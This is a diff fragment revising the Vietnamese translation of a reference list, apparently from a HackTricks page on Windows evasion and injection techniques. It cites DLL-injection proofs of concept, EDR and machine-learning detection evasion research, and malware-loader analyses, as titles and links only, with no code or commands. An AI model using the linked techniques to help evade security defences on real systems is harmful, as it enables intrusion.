+- [37] [Kết xuất-GUY - BTR_CLI](https://github.com/Dump-GUY/BTR_CLI)
+- [38] [Mã đồng hành Function Peekaboo của MDSec](https://github.com/mdsecactivebreach/functionpeekaboo)
+- [39] [MDSec - Function Peekaboo: Tạo các hàm tự che giấu bằng LLVM](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
+- [40] [Tài liệu Microsoft - VirtualProtect](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualprotect)
+- [41] [TwoSevenOneT - mã nguồn InjectSetConsole](https://github.com/TwoSevenOneT/InjectSetConsole)
+- [42] [Microsoft Learn - hàm CreatePipe](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
 - [43] [Microsoft Learn - Tạo tiến trình con với đầu vào và đầu ra được chuyển hướng](https://learn.microsoft.com/en-us/windows/win32/procthread/creating-a-child-process-with-redirected-input-and-output)
 - [44] [Praetorian - GhostPack Necromancy: Tái tạo công cụ C# bằng WasmForge](https://praetorian.com/blog/wasmforge-csharp-ghostpack-edr-evasion)
 - [45] [WasmForge - Biên dịch dự án C# / .NET](https://github.com/praetorian-inc/wasmforge/blob/main/docs/CSHARP.md)
-- [46] [Proof-of-concept và mã nguồn DLLParty](https://github.com/epersic/DLLParty)
-- [47] [DLLParty — Lạm dụng nội bộ thread pool để inject DLL không cần shellcode](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
-- [48] [Bộ dữ liệu benchmark EMBER2024 và công cụ thrember](https://github.com/FutureComputing4AI/EMBER2024)
-- [49] [Dùng EMBER2024 để đánh giá implant red team](https://mez0.cc/posts/evaluating-implants-with-ember/)
-- [50] [MSec Operations – Né tránh các cơ chế phát hiện dựa trên machine learning](https://msecops.de/blog/posts/ml-evasion/)
-- [51] [Kaspersky Securelist – Framework nạp .NET dựa trên XAML NetamLoader](https://securelist.com/netamloader/121676)
-- [52] [Microsoft Learn – Enum AMSI_RESULT](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
+- [46] [Bằng chứng khái niệm và mã nguồn DLLParty](https://github.com/epersic/DLLParty)
+- [47] [DLLParty — Lạm dụng các thành phần nội bộ của nhóm luồng để chèn DLL không cần shellcode](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
+- [48] [Bộ dữ liệu chuẩn EMBER2024 và bộ công cụ thrember](https://github.com/FutureComputing4AI/EMBER2024)
+- [49] [Sử dụng EMBER2024 để đánh giá các implant của đội đỏ](https://mez0.cc/posts/evaluating-implants-with-ember/)
+- [50] [MSec Operations – Né tránh các phương thức phát hiện dựa trên học máy](https://msecops.de/blog/posts/ml-evasion/)
+- [51] [Kaspersky Securelist – Khung tải .NET dựa trên XAML NetamLoader](https://securelist.com/netamloader/121676)
+- [52] [Microsoft Learn – Kiểu liệt kê AMSI_RESULT](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
 - [53] [Microsoft Learn – Phương thức IAntimalware::Scan](https://learn.microsoft.com/en-us/windows/win32/api/amsi/nf-amsi-iantimalware-scan)
 - [54] [Zscaler ThreatLabz - Phân tích kỹ thuật 2CLoader](https://zscaler.com/blogs/security-research/2cloader-new-malware-loader-delivering-vidar-and-remus)
-- [55] [Tổng quan về tprtdll-Injection và danh mục export](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
-- [56] [PoC self-injection Trusted-twin](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
-- [57] [PoC cross-process injection Trusted-twin](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
+- [55] [Tổng quan về tprtdll-Injection và danh mục hàm xuất](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
+- [56] [PoC tự tiêm Trusted-twin](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
+- [57] [PoC tiêm vào tiến trình khác của Trusted-twin](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
 
 {{#include ../banners/hacktricks-training.md}}
